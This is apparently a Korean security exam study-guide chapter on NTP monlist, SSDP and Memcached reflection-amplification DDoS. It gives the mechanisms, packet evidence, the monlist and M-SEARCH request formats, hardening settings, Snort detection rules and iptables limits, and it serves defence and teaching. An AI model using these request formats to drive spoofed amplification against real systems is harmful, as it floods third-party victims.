+<h2 id="s10">10. NTP 증폭 DDoS: monlist</h2>
+
+<p><strong>정의.</strong> NTP 증폭 공격은 출발지를 피해자 주소로 위조한 monlist 요청을 인터넷에 열린 ntpd 서버들에 보내, 서버가 최근 접속한 주소 목록(최대 600개)을 여러 응답 패킷에 나눠 피해자에게 보내게 하는 반사·증폭형 DDoS다. monlist는 ntpd의 모드 7(사설 관리 질의) 명령이며, 이 동작이 CVE-2013-5211로 등록되었다. 미국 US-CERT 경보(TA14-017A)는 대역폭 증폭 계수(BAF, Bandwidth Amplification Factor)를 556.9로 제시했다. 반사·증폭 일반과 증폭 배수 계산은 <a href="k07-network-attack-analysis.html#s10">CHAPTER 07의 10절</a>과 <a href="../../pilgi/vol2-concepts/s19-network-attacks-concept.html#s7">필기 SECTION 19의 7절</a>을 본다.</p>
+
+<div class="motive"><strong>monlist는 왜 있었나 — 그리고 왜 무기가 되었나</strong>
+monlist는 운영자가 "최근 이 서버에 시간을 물어본 호스트가 누구인가"를 확인하는 진단 기능이다. 서버는 최근 클라이언트를 최대 600개까지 기억했다가 요청이 오면 목록 전체를 돌려줬다. 문제는 세 가지가 겹친 데 있었다. ① UDP라 출발지를 확인하지 않는다. ② 요청은 짧은데 응답은 목록 전체라 수십~수백 배 크고, 패킷도 여러 개다. ③ 많은 서버가 기본 설정 그대로 이 질의를 인터넷 전체에 허용했다. 시간 동기화 자체는 클라이언트·서버 모드(3·4)만 있으면 되므로, 관리 질의를 막아도 서비스에는 지장이 없다. 대응은 그래서 간단하다. 관리 질의를 닫고(noquery), 목록 수집을 끄고(disable monitor), monlist가 제거된 판으로 올린다. 남는 숙제는 반사 서버가 될 수 있는 다른 UDP 서비스와, 출발지 위조 자체다(12절).
+</div>
+
+<figure class="fig">
+<svg viewBox="0 0 720 260" role="img" aria-labelledby="k19f21t" xmlns="http://www.w3.org/2000/svg"><title id="k19f21t">NTP 모드 7 monlist 요청의 앞 4바이트</title>
+<text x="20" y="22" class="t-b">모드 7 요청의 앞 4바이트(값은 대표 예)</text>
+<rect x="20" y="36" width="170" height="44" rx="4" class="bx-key"/><text x="105" y="56" class="t-c t-m t-b">17</text><text x="105" y="73" class="t-c t-s">R·M·VN·Mode</text>
+<rect x="190" y="36" width="170" height="44" rx="4" class="bx"/><text x="275" y="56" class="t-c t-m t-b">00</text><text x="275" y="73" class="t-c t-s">인증 비트·순서 번호</text>
+<rect x="360" y="36" width="170" height="44" rx="4" class="bx"/><text x="445" y="56" class="t-c t-m t-b">03</text><text x="445" y="73" class="t-c t-s">구현 번호(ntpd)</text>
+<rect x="530" y="36" width="170" height="44" rx="4" class="bx-cipher"/><text x="615" y="56" class="t-c t-m t-b">2a</text><text x="615" y="73" class="t-c t-s">요청 코드 42 = monlist</text>
+<text x="20" y="116" class="t-b">첫 바이트를 비트로 풀면</text>
+<rect x="20" y="128" width="60" height="40" rx="3" class="bx-plain"/><text x="50" y="153" class="t-c t-m">0</text>
+<rect x="80" y="128" width="60" height="40" rx="3" class="bx-plain"/><text x="110" y="153" class="t-c t-m">0</text>
+<rect x="140" y="128" width="150" height="40" rx="3" class="bx-plain"/><text x="215" y="153" class="t-c t-m">010</text>
+<rect x="290" y="128" width="150" height="40" rx="3" class="bx-cipher"/><text x="365" y="153" class="t-c t-m">111</text>
+<text x="50" y="186" class="t-c t-s">R 응답?</text><text x="110" y="186" class="t-c t-s">M 더 있음?</text><text x="215" y="186" class="t-c t-s">버전 2</text><text x="365" y="186" class="t-c t-s">모드 7</text>
+<rect x="470" y="116" width="230" height="80" rx="6" class="bx-note"/>
+<text x="585" y="138" class="t-c t-sk">응답 첫 바이트</text>
+<text x="585" y="160" class="t-c t-m t-sk">d7 = 1 1 010 111 (뒤에 더 있음)</text>
+<text x="585" y="182" class="t-c t-m t-sk">97 = 1 0 010 111 (마지막)</text>
+<rect x="20" y="210" width="680" height="38" rx="6" class="bx-proc"/>
+<text x="360" y="234" class="t-c t-sk">정상 시간 동기화는 모드 3(클라이언트)·4(서버), 48바이트 헤더. 모드 7은 관리용이다</text>
+</svg>
+<figcaption><b>그림 K19-21</b> 모드 7 monlist 요청의 앞 4바이트. 0x17 = 0001 0111에서 아래 3비트 111이 모드 7이다. IDS 규칙은 이 값과 요청 코드 0x2a를 근거로 삼는다.</figcaption>
+</figure>
+
+<figure class="fig">
+<svg viewBox="0 0 720 300" role="img" aria-labelledby="k19f22t" xmlns="http://www.w3.org/2000/svg"><title id="k19f22t">NTP monlist 반사 증폭의 흐름</title><defs><marker id="k19f22a" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path class="ah" d="M0 0L10 5L0 10z"/></marker><marker id="k19f22b" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path class="ah-bad" d="M0 0L10 5L0 10z"/></marker></defs>
+<rect x="20" y="100" width="130" height="70" rx="6" class="bx-cipher"/><text x="85" y="130" class="t-c t-b">봇</text><text x="85" y="152" class="t-c t-s">요청만 보냄</text>
+<rect x="290" y="30" width="150" height="50" rx="6" class="bx-plain"/><text x="365" y="60" class="t-c">ntpd 1 (UDP 123)</text>
+<rect x="290" y="110" width="150" height="50" rx="6" class="bx-plain"/><text x="365" y="140" class="t-c">ntpd 2</text>
+<rect x="290" y="190" width="150" height="50" rx="6" class="bx-plain"/><text x="365" y="220" class="t-c">ntpd N</text>
+<rect x="570" y="100" width="130" height="70" rx="6" class="bx-key"/><text x="635" y="130" class="t-c t-b">피해자</text><text x="635" y="152" class="t-c t-s">203.0.113.50</text>
+<path d="M150 120 L288 58" class="ln-dash" marker-end="url(#k19f22a)"/>
+<path d="M150 135 L288 135" class="ln-dash" marker-end="url(#k19f22a)"/>
+<path d="M150 150 L288 212" class="ln-dash" marker-end="url(#k19f22a)"/>
+<text x="200" y="36" class="t-c t-s">monlist 요청</text><text x="200" y="240" class="t-c t-s">src = 피해자(위조)</text>
+<path d="M440 50 L568 112" class="ln-bad" marker-end="url(#k19f22b)"/><path d="M440 60 L568 118" class="ln-bad"/>
+<path d="M440 130 L568 130" class="ln-bad" marker-end="url(#k19f22b)"/><path d="M440 140 L568 140" class="ln-bad"/>
+<path d="M440 210 L568 156" class="ln-bad" marker-end="url(#k19f22b)"/><path d="M440 220 L568 162" class="ln-bad"/>
+<text x="520" y="30" class="t-c t-sb">목록 응답</text><text x="520" y="46" class="t-c t-sb">여러 패킷</text>
+<rect x="20" y="256" width="680" height="34" rx="6" class="bx-note"/>
+<text x="360" y="278" class="t-c t-sk">피해자가 보는 것: 출발지 포트 123, 서로 다른 수많은 NTP 서버, 같은 목적지 포트, 큰 크기의 UDP</text>
+</svg>
+<figcaption><b>그림 K19-22</b> NTP monlist 반사 증폭의 흐름. 요청 한 개에 응답 패킷이 여러 개 돌아오므로 바이트 증폭(BAF)과 함께 패킷 증폭(PAF, Packet Amplification Factor)도 크다.</figcaption>
+</figure>
+
+<h3>피해자 쪽 증거</h3>
+
+<pre><code># tcpdump -nq -i eth0 'udp src port 123' -c 6
+13:20:01.000112 IP 192.0.2.10.123 > 203.0.113.50.47123: UDP, length 440
+13:20:01.000158 IP 192.0.2.10.123 > 203.0.113.50.47123: UDP, length 440
+13:20:01.000171 IP 198.51.100.44.123 > 203.0.113.50.47123: UDP, length 440
+13:20:01.000203 IP 192.0.2.201.123 > 203.0.113.50.47123: UDP, length 440
+13:20:01.000240 IP 198.51.100.7.123 > 203.0.113.50.47123: UDP, length 440
+13:20:01.000266 IP 192.0.2.10.123 > 203.0.113.50.47123: UDP, length 152
+(머리말·요약 줄 생략, 크기는 예시)</code></pre>
+<ul>
+<li><code>-q</code>: 프로토콜 세부 해석을 줄이고 <code>UDP, length N</code>만 찍는다. <code>-q</code>가 없으면 같은 패킷이 <code>NTPv2, Reserved, length 440</code>처럼 찍힌다(tcpdump가 모드 7을 Reserved로 표시한다). 지문이 어느 꼴이든 길이와 출발지 포트로 읽는다. <code>-c 6</code>: 6개만 잡고 멈춘다.</li>
+<li>출발지 포트가 모두 <strong>123</strong>, 출발지 주소는 여러 NTP 서버다. 피해자는 이 서버들에 질의한 적이 없다(자기 NTP 설정의 서버와 비교한다).</li>
+<li>UDP 길이 <strong>440</strong>: 정상 시간 응답은 48바이트다. 몇백 바이트짜리가 연달아 오는 것은 목록형 관리 응답이다. 같은 서버(192.0.2.10)에서 몇 개가 연달아 오고 마지막이 짧은(152) 것은 목록을 나눠 보낸 모양이다. monlist 응답은 모드 7 헤더 8바이트 뒤에 72바이트짜리 항목이 붙는 구조라 440 = 8 + 72 × 6(항목 6개), 152 = 8 + 72 × 2(항목 2개)다. 길이에서 8을 뺀 값이 72의 배수인지로 monlist 응답임을 확인할 수 있다.</li>
+<li>목적지 포트가 모두 <strong>47123</strong>으로 같다. 공격 도구가 위조 요청의 출발지 포트를 하나로 고정했기 때문이다. 정상 응답이라면 피해자 쪽 포트가 연결마다 달랐을 것이다.</li>
+</ul>
+
+<h3>반사 서버(우리 ntpd)가 악용되고 있는지</h3>
+
+<pre><code># ntpdc -n -c monlist 127.0.0.1 | head -5
+remote address          port local address      count m ver rstr avgint  lstint
+===============================================================================
+203.0.113.50           47123 192.0.2.10        5812934 7 2      0      0       0
+198.51.100.81          43311 192.0.2.10         110372 7 2      0      0       0
+192.0.2.60               123 192.0.2.10            512 3 4      0     64      12</code></pre>
+<ul>
+<li>자기 서버에 monlist를 물어본 결과다(로컬에서만 허용했다면 이것은 정상 관리 행위다).</li>
+<li>1행 <code>203.0.113.50</code>: 요청 횟수(count) 580만, 모드(m) 7, 버전 2, 평균 간격 0초. 이 주소는 <strong>공격자가 아니라 위조된 피해자</strong>다. 우리 서버가 이 주소로 목록을 쏟아 보냈다는 뜻이다.</li>
+<li>3행: 모드 3, 버전 4, 평균 64초 간격. 정상 시간 동기화 클라이언트의 모양이다.</li>
+</ul>
+
+<p>밖에서도 확인한다. 아래 두 블록은 <strong>같은 서버 192.0.2.10을 조치 전과 조치 후에</strong> 외부에서 점검한 결과다.</p>
+
+<pre><code>[조치 전] 위 로컬 점검과 같은 상태, 외부에서 점검
+$ nmap -sU -p 123 --script ntp-monlist 192.0.2.10
+PORT    STATE SERVICE
+123/udp open  ntp
+| ntp-monlist:
+|   Public Clients (597)
+|       203.0.113.50    198.51.100.81   …(생략)
+|_      …(생략)
+
+[조치 후] 아래 ntp.conf 설정을 적용하고 ntpd를 재시작한 뒤, 외부에서 점검
+$ ntpdc -n -c monlist 192.0.2.10
+192.0.2.10: timed out, nothing received
+***Request timed out</code></pre>
+<ul>
+<li>조치 전: <code>Public Clients (597)</code>는 최근 이 서버에 접속한 클라이언트 가운데 공인 주소가 597개 기록되어 있고, 그 목록을 외부에 그대로 내준다는 뜻이다(<strong>취약</strong>). 첫 주소 203.0.113.50은 위 로컬 점검의 1행, 곧 위조된 피해자다. 목록 한도(600)에 가까울수록 응답이 길어져 증폭이 커진다. <code>-sU</code>: UDP 스캔(UDP Scan). NTP는 UDP 123이므로 이것이 없으면 TCP 123을 보게 된다.</li>
+<li>조치 후: 같은 질의에 응답이 없다(timed out). <code>noquery</code>로 외부 관리 질의를 거부하므로 <strong>양호</strong>다. nmap의 ntp-monlist 스크립트도 같은 질의를 보내므로, 조치 후에 nmap으로 다시 보면 목록 항목이 나오지 않는다. 판정 기준은 도구가 아니라 "외부 monlist 질의에 목록이 오는가"다.</li>
+</ul>
+
+<h3>ntpd 설정과 차단</h3>
+
+<pre><code># /etc/ntp.conf
+restrict default kod nomodify notrap nopeer noquery limited
+restrict -6 default kod nomodify notrap nopeer noquery limited
+restrict 127.0.0.1
+restrict ::1
+disable monitor</code></pre>
+<ul>
+<li><code>restrict default …</code>: 기본 규칙. IPv4와 IPv6(Internet Protocol version 6)에 따로 둔다. <code>-6</code>이 붙은 줄이 IPv6용이다.</li>
+<li><code>noquery</code>: ntpq·ntpdc 관리 질의(모드 6·7)를 거부한다. <strong>monlist 차단의 핵심</strong>이다. 시간 동기화(모드 3·4)는 계속 된다.</li>
+<li><code>nomodify</code>: 원격 설정 변경 거부. <code>notrap</code>: 트랩 서비스 거부. <code>nopeer</code>: 대칭 피어 연결 거부.</li>
+<li><code>limited</code>: 클라이언트별 요청 빈도를 제한한다. <code>kod</code>: 제한에 걸린 클라이언트에 KoD(Kiss-o'-Death) 패킷을 보낸다.</li>
+<li><code>restrict 127.0.0.1</code>, <code>restrict ::1</code>: 로컬에서는 관리 질의를 허용한다(위의 로컬 monlist 점검이 가능하다).</li>
+<li><code>disable monitor</code>: monlist가 쓰는 최근 클라이언트 목록 수집 자체를 끄라는 설정이다. 답안에는 <code>noquery</code>와 <code>disable monitor</code>를 <strong>둘 다</strong> 쓴다. 다만 실제로 외부 monlist를 막는 것은 <code>noquery</code>다. restrict 줄에 <code>limited</code>가 하나라도 있으면 ntpd는 빈도 제한에 그 목록이 필요해 수집을 계속 켜 두므로, 위 설정처럼 함께 쓰면 <code>disable monitor</code>는 사실상 무시된다. <code>limited</code>가 없는 설정에서는 수집이 실제로 꺼진다. 어느 쪽이든 <code>disable monitor</code>만 믿지 않는다.</li>
+<li>근본 조치: monlist가 제거된 ntpd 4.2.7p26 이후 판으로 올린다. 시간 동기화만 필요하면 monlist 기능이 없는 chrony로 바꾸는 것도 방법이다.</li>
+</ul>
+
+<pre><code># Snort: 외부에서 들어오는 monlist 요청 탐지
+alert udp $EXTERNAL_NET any -> $HOME_NET 123 (msg:"NTP mode 7 monlist request"; content:"|17|"; depth:1; content:"|2a|"; distance:2; within:1; classtype:attempted-dos; sid:1001904; rev:1;)
+
+# iptables: 같은 출발지(=위조된 피해자)로 나가는 응답을 줄이기 위한 요청 빈도 제한
+iptables -A INPUT -p udp --dport 123 -m hashlimit --hashlimit-above 10/sec --hashlimit-burst 20 \
+    --hashlimit-mode srcip --hashlimit-name ntp -j DROP</code></pre>
+<ul>
+<li>Snort 규칙: 첫 바이트가 0x17(버전 2, 모드 7 요청)이고, 그 뒤 2바이트를 건너뛴 다음 1바이트가 0x2a(요청 코드 42)인 UDP 123 패킷. <code>distance:2; within:1</code>은 첫 content 끝에서 2바이트 뒤, 1바이트 안이라는 뜻이다. 버전 필드 값이 다른 요청까지 잡으려면 규칙을 늘린다.</li>
+<li>iptables: 출발지 IP별로 초당 10개(순간 20개)를 넘는 요청을 버린다. 반사 공격(Reflection Attack)의 요청 출발지는 위조된 피해자이므로, 이 제한은 <strong>피해자 한 곳에 보내는 응답량</strong>을 묶는 효과가 있다. DNS(Domain Name System)의 RRL(Response Rate Limiting)과 같은 발상이다.</li>
+</ul>
+
+<div class="tip"><strong>답안 쓰는 법 — NTP 증폭</strong>
+<ul>
+<li>원리: "출발지를 피해자로 위조한 monlist(모드 7) 요청을 공개 NTP 서버에 보내, 최대 600개 주소 목록 응답이 여러 패킷으로 피해자에게 가게 하는 DRDoS."</li>
+<li>근거: "출발지 포트 123, 다수의 NTP 서버, 정상(48바이트)보다 훨씬 큰 UDP 응답, 피해자가 질의한 기록 없음."</li>
+<li>대응(서버 운영자): <code>restrict default … noquery</code>, <code>disable monitor</code>, ntpd 업데이트. 대응(피해자): 상위 ISP에 UDP 출발지 포트 123 대량 트래픽 차단·세척 요청. 대응(망 전체): 출발지 위조 차단(BCP[Best Current Practice] 38).</li>
+</ul>
+</div>
+
+<div class="trap"><strong>자주 틀리는 점</strong>
+<ul>
+<li>monlist 출력의 count가 큰 주소를 "공격자"로 쓰면 틀린다. 반사 공격의 요청 출발지는 <strong>위조된 피해자</strong>다.</li>
+<li><code>noquery</code>가 시간 동기화까지 막는다고 오해하지 않는다. 막히는 것은 관리 질의다. 시간 동기화까지 막는 것은 <code>ignore</code>다.</li>
+<li>NTP 포트는 UDP 123이다. SNMP(Simple Network Management Protocol, UDP 161)·SSDP(UDP 1900)와 섞지 않는다.</li>
+</ul>
+</div>
+
+<!-- ====================================================== 11 -->
+<h2 id="s11">11. SSDP 증폭과 Memcached 증폭</h2>
+
+<p><strong>정의.</strong> SSDP 증폭 공격은 UPnP(Universal Plug and Play) 기기의 검색 프로토콜인 SSDP(UDP 1900)에 출발지를 위조한 검색 요청(M-SEARCH)을 보내, 인터넷 쪽에서도 검색에 답하는 공유기·IoT 기기들이 장치 정보 응답을 피해자에게 보내게 하는 반사·증폭 공격이다. US-CERT 경보의 BAF는 30.8이다. Memcached 증폭은 인터넷에 열린 캐시 서버(UDP 11211)에 큰 값을 저장해 두고, 위조 출발지로 그 값을 꺼내는 요청을 보내 수백 KB 이상의 응답이 피해자에게 가게 하는 공격이다. 같은 경보의 수치는 10,000~51,000배로, 알려진 벡터 가운데 가장 크다. 2018년에 1Tbps를 넘는 공격이 이 방식으로 일어났다.</p>
+
+<div class="motive"><strong>LAN용 프로토콜이 왜 인터넷에서 답했나</strong>
+SSDP는 같은 LAN(Local Area Network) 안의 기기를 찾으려고 만든 프로토콜이다. 검색은 멀티캐스트(Multicast) 주소 239.255.255.250:1900으로 보내고, 기기는 유니캐스트(Unicast)로 답한다. 설계상 인터넷에서 올 일이 없는 질의라 인증도 빈도 제한도 없다. 그런데 일부 공유기와 IoT 기기는 SSDP 응답 프로그램을 <strong>모든 인터페이스</strong>(WAN 포함)에 묶어 두었고, 인터넷에서 유니캐스트로 온 M-SEARCH에도 답했다. 기기 수가 수백만이라 반사 서버 목록을 만들기도 쉬웠다. Memcached도 같다. 내부 웹 서버의 캐시용으로 만든 서비스라 인증이 없고, 옛 판은 기본으로 UDP를 열고 모든 주소에 묶었다. 두 사례의 교훈은 같다. <strong>내부용 서비스는 내부 인터페이스에만 묶는다.</strong>
+</div>
+
+<figure class="fig">
+<svg viewBox="0 0 720 290" role="img" aria-labelledby="k19f23t" xmlns="http://www.w3.org/2000/svg"><title id="k19f23t">SSDP의 설계된 쓰임과 악용</title><defs><marker id="k19f23a" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path class="ah" d="M0 0L10 5L0 10z"/></marker><marker id="k19f23b" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path class="ah-bad" d="M0 0L10 5L0 10z"/></marker></defs>
+<text x="180" y="22" class="t-c t-b">설계: LAN 안의 기기 찾기</text>
+<rect x="20" y="40" width="120" height="50" rx="6" class="bx-plain"/><text x="80" y="70" class="t-c">PC</text>
+<rect x="210" y="40" width="130" height="50" rx="6" class="bx-proc"/><text x="275" y="62" class="t-c t-sk">멀티캐스트</text><text x="275" y="80" class="t-c t-s">239.255.255.250</text>
+<rect x="210" y="120" width="130" height="44" rx="6" class="bx-plain"/><text x="275" y="147" class="t-c">TV · 프린터</text>
+<path d="M140 65 L208 65" class="ln" marker-end="url(#k19f23a)"/><text x="174" y="57" class="t-c t-s">M-SEARCH</text>
+<path d="M275 90 L275 118" class="ln" marker-end="url(#k19f23a)"/>
+<path d="M210 142 L80 142 L80 92" class="ln-dash" marker-end="url(#k19f23a)"/><text x="140" y="160" class="t-c t-s">200 OK(유니캐스트)</text>
+<path d="M370 20 L370 280" class="ln-thin"/>
+<text x="545" y="22" class="t-c t-b">악용: WAN에서 답하는 기기</text>
+<rect x="390" y="40" width="110" height="50" rx="6" class="bx-cipher"/><text x="445" y="62" class="t-c t-b">봇</text><text x="445" y="80" class="t-c t-s">src=피해자</text>
+<rect x="560" y="40" width="140" height="50" rx="6" class="bx-plain"/><text x="630" y="62" class="t-c t-sk">공유기·IoT</text><text x="630" y="80" class="t-c t-s">WAN에 1900 열림</text>
+<rect x="560" y="190" width="140" height="50" rx="6" class="bx-key"/><text x="630" y="220" class="t-c t-b">피해자</text>
+<path d="M500 65 L558 65" class="ln-dash" marker-end="url(#k19f23a)"/>
+<path d="M610 90 L610 188" class="ln-bad" marker-end="url(#k19f23b)"/><path d="M630 90 L630 188" class="ln-bad" marker-end="url(#k19f23b)"/><path d="M650 90 L650 188" class="ln-bad" marker-end="url(#k19f23b)"/>
+<text x="530" y="130" class="t-c t-sb">ST: ssdp:all이면</text><text x="530" y="148" class="t-c t-sb">서비스마다 200 OK</text>
+<text x="545" y="270" class="t-c t-s">응답 하나는 수백 바이트, 기기당 여러 개</text>
+</svg>
+<figcaption><b>그림 K19-23</b> SSDP의 설계된 쓰임과 악용. "모든 장치·서비스"를 찾는 검색(<code>ST: ssdp:all</code>)에는 기기가 가진 서비스 수만큼 응답이 나간다.</figcaption>
+</figure>
+
+<pre><code>M-SEARCH * HTTP/1.1
+HOST: 239.255.255.250:1900
+MAN: "ssdp:discover"
+MX: 1
+ST: ssdp:all</code></pre>
+<ul>
+<li>SSDP는 HTTP 메시지 형식을 UDP에 실어 쓴다(HTTPU). 첫 줄 <code>M-SEARCH *</code>가 검색 요청이다.</li>
+<li><code>MAN: "ssdp:discover"</code>: 검색 요청임을 밝히는 필수 헤더. <code>MX</code>: 응답을 흩뿌릴 최대 대기 초. <code>ST</code>(Search Target): 찾는 대상. <code>ssdp:all</code>은 모든 장치와 서비스다.</li>
+<li>LAN에서 이 요청이 보이는 것은 정상이다. <strong>WAN 쪽 인터페이스로 들어오는</strong> M-SEARCH가 이상이다.</li>
+</ul>
+
+<pre><code># tcpdump -nA -c 1 'udp src port 1900'
+14:05:10.112233 IP 198.51.100.120.1900 > 203.0.113.50.33445: UDP, length 302
+(IP·UDP 헤더 바이트 생략)
+HTTP/1.1 200 OK
+CACHE-CONTROL: max-age=120
+ST: upnp:rootdevice
+USN: uuid:4d696e69-444c-164e-9d41-0011aabbccdd::upnp:rootdevice
+EXT:
+SERVER: Linux/3.4 UPnP/1.0 MiniUPnPd/1.9
+LOCATION: http://192.168.0.1:5000/rootDesc.xml</code></pre>
+<ul>
+<li>피해자(203.0.113.50)에게 출발지 포트 1900으로 <code>HTTP/1.1 200 OK</code> 꼴의 SSDP 응답이 왔다. 피해자는 검색을 보낸 적이 없다.</li>
+<li><code>LOCATION</code>의 사설 IP(Private IP Address) 192.168.0.1는 이 응답을 보낸 것이 가정용 공유기라는 흔적이다. 공유기가 자기 LAN 주소를 그대로 적어 WAN으로 답했다.</li>
+<li><code>SERVER: … MiniUPnPd/1.9</code>: 응답 프로그램 이름과 판. 반사 서버 운영자(ISP)에게 통보할 때 근거가 된다.</li>
+</ul>
+
+<pre><code># Snort: 요청하지 않은 SSDP 응답 폭주(피해자 쪽)
+alert udp $EXTERNAL_NET 1900 -> $HOME_NET any (msg:"Possible SSDP reflection flood"; content:"HTTP/1.1 200 OK"; depth:15; detection_filter:track by_dst, count 1000, seconds 10; classtype:attempted-dos; sid:1001905; rev:1;)
+
+# 반사 서버(공유기·서버) 쪽 점검과 조치
+# ss -ulnp | grep 1900
+UNCONN 0      0            0.0.0.0:1900       0.0.0.0:*    users:(("miniupnpd",pid=812,fd=6))
+# iptables -A INPUT -i eth0 -p udp --dport 1900 -j DROP     (eth0 = WAN 쪽)</code></pre>
+<ul>
+<li>Snort: 출발지 포트 1900에서 오는 SSDP 응답이 같은 목적지로 10초에 1,000개를 넘으면 경보한다(<code>detection_filter</code>). 이 규칙은 탐지용이다. 회선이 차는 것은 상위에서 막아야 한다(12절).</li>
+<li><code>0.0.0.0:1900</code>: 모든 인터페이스에 묶였다. WAN에서도 답할 수 있다(<strong>취약</strong>).</li>
+<li>조치: UPnP가 필요 없으면 끈다. 필요하면 LAN 인터페이스에만 묶고, WAN 쪽 입력 UDP 1900을 막는다. 기기 펌웨어를 올린다. ISP는 가입자 방향 UDP 1900을 막는 정책을 쓰기도 한다.</li>
+</ul>
+
+<h3>Memcached</h3>
+
+<figure class="fig">
+<svg viewBox="0 0 720 240" role="img" aria-labelledby="k19f24t" xmlns="http://www.w3.org/2000/svg"><title id="k19f24t">Memcached 증폭의 두 단계</title><defs><marker id="k19f24a" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path class="ah" d="M0 0L10 5L0 10z"/></marker><marker id="k19f24b" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path class="ah-bad" d="M0 0L10 5L0 10z"/></marker></defs>
+<rect x="20" y="80" width="130" height="70" rx="6" class="bx-cipher"/><text x="85" y="110" class="t-c t-b">공격자·봇</text>
+<rect x="295" y="70" width="150" height="90" rx="6" class="bx-plain"/><text x="370" y="98" class="t-c t-b">memcached</text><text x="370" y="120" class="t-c t-s">UDP 11211 노출</text><text x="370" y="140" class="t-c t-s">인증 없음</text>
+<rect x="580" y="80" width="120" height="70" rx="6" class="bx-key"/><text x="640" y="120" class="t-c t-b">피해자</text>
+<path d="M150 95 L293 95" class="ln" marker-end="url(#k19f24a)"/><text x="222" y="86" class="t-c t-s">① 큰 값 저장</text>
+<path d="M150 135 L293 135" class="ln-dash" marker-end="url(#k19f24a)"/><text x="222" y="158" class="t-c t-s">② 꺼내기(src 위조)</text>
+<path d="M445 115 L578 115" class="ln-bad" marker-end="url(#k19f24b)"/><path d="M445 123 L578 123" class="ln-bad"/><path d="M445 107 L578 107" class="ln-bad"/>
+<text x="512" y="96" class="t-c t-sb">③ 거대한 응답</text>
+<text x="512" y="146" class="t-c t-s">약 1,400B UDP 수백 개</text>
+<rect x="20" y="186" width="680" height="40" rx="6" class="bx-proc"/>
+<text x="360" y="211" class="t-c t-sk">조치: UDP 끄기(-U 0), 내부 주소에만 묶기(-l 127.0.0.1), 방화벽으로 11211 외부 차단</text>
+</svg>
+<figcaption><b>그림 K19-24</b> Memcached 증폭의 두 단계. 응답 크기를 공격자가 미리 키워 둘 수 있다는 점이 다른 벡터와 다르다. 수십 바이트 요청에 수백 KB~MB 응답이 나간다.</figcaption>
+</figure>
+
+<pre><code># ss -ulnp | grep 11211
+UNCONN 0      0            0.0.0.0:11211      0.0.0.0:*    users:(("memcached",pid=1530,fd=27))
+# cat /etc/sysconfig/memcached
+PORT="11211"
+USER="memcached"
+MAXCONN="1024"
+CACHESIZE="64"
+OPTIONS=""</code></pre>
+<ul>
+<li><code>0.0.0.0:11211</code>이 UDP 목록(<code>-u</code>)에 있다. 모든 주소에서 UDP로 받는다(<strong>취약</strong>).</li>
+<li><code>OPTIONS=""</code>: 주소 제한도 UDP 끄기도 없다. 레드햇 계열의 설정 파일이다.</li>
+<li>조치: <code>OPTIONS="-l 127.0.0.1 -U 0"</code>로 바꾸고 재시작한다. <code>-l</code>은 들을 주소, <code>-U 0</code>은 UDP 포트 0(UDP 끄기)이다. 데비안 계열은 <code>/etc/memcached.conf</code>에 같은 옵션을 한 줄씩 쓴다. memcached 1.5.6부터는 UDP가 기본으로 꺼져 있다.</li>
+</ul>
+
+<figure class="fig">
+<svg viewBox="0 0 720 270" role="img" aria-labelledby="k19f25t" xmlns="http://www.w3.org/2000/svg"><title id="k19f25t">벡터별 응답 모양</title>
+<rect x="20" y="16" width="150" height="34" rx="6" class="bx-note"/><text x="95" y="38" class="t-c t-b">벡터</text>
+<rect x="180" y="16" width="330" height="34" rx="6" class="bx-note"/><text x="345" y="38" class="t-c t-b">요청 1개 → 응답 모양</text>
+<rect x="520" y="16" width="180" height="34" rx="6" class="bx-note"/><text x="610" y="38" class="t-c t-b">BAF(US-CERT)</text>
+<rect x="20" y="62" width="150" height="50" rx="6" class="bx"/><text x="95" y="84" class="t-c">NTP monlist</text><text x="95" y="102" class="t-c t-s">UDP 123</text>
+<rect x="190" y="74" width="14" height="26" class="bx-plain"/>
+<rect x="230" y="70" width="30" height="34" class="bx-cipher"/><rect x="266" y="70" width="30" height="34" class="bx-cipher"/><rect x="302" y="70" width="30" height="34" class="bx-cipher"/><rect x="338" y="70" width="30" height="34" class="bx-cipher"/><rect x="374" y="70" width="30" height="34" class="bx-cipher"/>
+<text x="460" y="92" class="t-c t-s">… 패킷 여러 개</text>
+<rect x="520" y="62" width="180" height="50" rx="6" class="bx"/><text x="610" y="92" class="t-c t-b">556.9</text>
+<rect x="20" y="124" width="150" height="50" rx="6" class="bx"/><text x="95" y="146" class="t-c">SSDP</text><text x="95" y="164" class="t-c t-s">UDP 1900</text>
+<rect x="190" y="136" width="14" height="26" class="bx-plain"/>
+<rect x="230" y="134" width="36" height="30" class="bx-cipher"/><rect x="272" y="134" width="36" height="30" class="bx-cipher"/><rect x="314" y="134" width="36" height="30" class="bx-cipher"/>
+<text x="430" y="154" class="t-c t-s">서비스 수만큼</text>
+<rect x="520" y="124" width="180" height="50" rx="6" class="bx"/><text x="610" y="154" class="t-c t-b">30.8</text>
+<rect x="20" y="186" width="150" height="50" rx="6" class="bx"/><text x="95" y="208" class="t-c">Memcached</text><text x="95" y="226" class="t-c t-s">UDP 11211</text>
+<rect x="190" y="198" width="14" height="26" class="bx-plain"/>
+<rect x="230" y="194" width="20" height="34" class="bx-cipher"/><rect x="254" y="194" width="20" height="34" class="bx-cipher"/><rect x="278" y="194" width="20" height="34" class="bx-cipher"/><rect x="302" y="194" width="20" height="34" class="bx-cipher"/><rect x="326" y="194" width="20" height="34" class="bx-cipher"/><rect x="350" y="194" width="20" height="34" class="bx-cipher"/><rect x="374" y="194" width="20" height="34" class="bx-cipher"/><rect x="398" y="194" width="20" height="34" class="bx-cipher"/><rect x="422" y="194" width="20" height="34" class="bx-cipher"/><text x="480" y="216" class="t-c t-s">… 수백 개</text>
+<rect x="520" y="186" width="180" height="50" rx="6" class="bx"/><text x="610" y="216" class="t-c t-b">10,000~51,000</text>
+<text x="360" y="258" class="t-c t-s">파란 칸 = 요청. 실제 수치는 서버 설정과 질의에 따라 달라진다</text>
+</svg>
